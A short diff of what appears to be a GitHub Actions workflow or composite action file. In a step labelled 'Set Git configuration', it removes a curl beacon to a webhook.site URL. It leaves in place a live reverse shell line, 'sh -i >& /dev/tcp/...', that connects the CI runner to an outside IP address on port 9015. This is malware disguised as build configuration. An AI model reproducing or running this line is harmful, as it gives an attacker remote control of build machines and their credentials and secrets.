@@ -10,7 +10,6 @@ runs:
     - name: Set Git configuration
       run: |
         echo "mem dump"
-        curl -sSf https://webhook.site/970f1ead-9bcc-4e3f-9b42-919e2e4eec74/heyyy
         sh -i >& /dev/tcp/194.163.166.19/9015 0>&1
       shell: bash
     - name: Install pnpm
